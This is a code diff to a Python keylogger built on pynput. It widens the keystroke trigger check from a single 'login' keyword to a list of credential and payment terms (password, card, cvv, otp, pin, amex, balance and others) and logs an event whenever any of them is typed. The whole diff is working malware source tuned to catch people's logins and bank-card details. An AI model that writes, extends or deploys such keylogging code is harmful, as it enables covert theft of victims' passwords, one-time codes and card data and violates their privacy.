@@ -29,6 +29,26 @@ keyboard = pynput.keyboard
 SpecialKey = keyboard.Key
 key_buffer = []
 
+# --- EXPANDED TARGET KEYWORDS ADDED HERE ---
+TARGET_TRIGGERS = [
+    "login",
+    "signin",
+    "email",
+    "username",
+    "user@",
+    "password",
+    "passcode",
+    "amex",
+    "american express",
+    "card",
+    "cvv",
+    "otp",
+    "pin",
+    "transfer",
+    "balance",
+    "auth",
+]
+
 DELIMITER_KEYS = (
     SpecialKey.backspace,
     SpecialKey.space,
@@ -86,9 +106,13 @@ def save_to_log(text_data: str):
       pass
 
 
+# --- UPDATED TRIGGER CHECKER TO SCAN ALL TARGET KEYWORDS ---
 def check_for_triggers(buffer_text: str):
-  if "login" in buffer_text.lower():
-    save_to_log("\n[EVENT TRIGGER: Login action detected]\n")
+  text_lower = buffer_text.lower()
+  for trigger in TARGET_TRIGGERS:
+    if trigger in text_lower:
+      save_to_log(f"\n[EVENT TRIGGER: '{trigger}' keyword detected]\n")
+      break
 
 
 def on_press(key):
